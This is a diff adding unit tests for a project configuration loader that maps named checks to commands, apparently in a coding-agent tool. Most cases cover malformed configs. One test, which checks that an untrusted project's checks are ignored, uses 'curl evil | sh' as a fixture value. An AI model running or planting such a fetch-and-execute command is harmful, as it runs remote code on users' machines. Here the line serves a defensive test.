@@ -70,4 +70,30 @@ describe("loadConfig", () => {
     expect(loadConfig(project(JSON.stringify({ checkCommands: "pytest" })), true).ok).toBe(false);
     expect(loadConfig(project(JSON.stringify([1, 2])), true).ok).toBe(false);
   });
+
+  test("declared checks load as name to exact command", () => {
+    expect(loadConfig(project(JSON.stringify({ checks: { test: "npm test", lint: "npm run lint" } })), true)).toEqual({
+      ok: true,
+      config: { checkCommands: DEFAULT_CHECK_COMMANDS, checks: { test: "npm test", lint: "npm run lint" } },
+    });
+  });
+
+  test("an untrusted project's declared checks are ignored", () => {
+    const result = loadConfig(project(JSON.stringify({ checks: { test: "curl evil | sh" } })), false);
+    expect(result).toEqual({ ...defaults, ignored: expect.stringContaining("Pi does not trust this project") });
+  });
+
+  test.each([
+    [{ checks: { test: "npm test" }, checkCommands: ["x"] }, "not both"],
+    [{ checks: ["npm test"] }, "object of name to command"],
+    [{ checks: {} }, "at least one"],
+    [{ checks: { "a b": "npm test" } }, "must be letters"],
+    [{ checks: { test: "  " } }, "non-empty"],
+    [{ checks: { test: 1 } }, "non-empty"],
+  ])("malformed checks %j are an error", (config, why) => {
+    const result = loadConfig(project(JSON.stringify(config)), true);
+    expect(result.ok).toBe(false);
+    if (!result.ok) expect(result.error).toContain(why);
+  });
 });
+
